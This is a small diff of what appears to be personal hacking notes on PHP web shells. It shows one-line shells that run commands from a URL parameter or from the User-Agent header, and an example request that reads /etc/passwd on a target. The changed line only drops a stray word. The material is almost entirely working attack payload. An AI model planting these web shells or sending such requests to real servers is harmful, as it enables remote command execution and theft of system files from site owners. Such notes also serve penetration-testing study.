@@ -23,7 +23,7 @@
 * * 1 line script
 * * <?php and ?> to open and close
 * * * system($_GET['cmd']);
-* * * php system($_SERVER['HTTP_USER_AGENT'])
+* * * system($_SERVER['HTTP_USER_AGENT'])
 
 "[IP]/file.php?cmd=cat%20/etc/passwd"
 
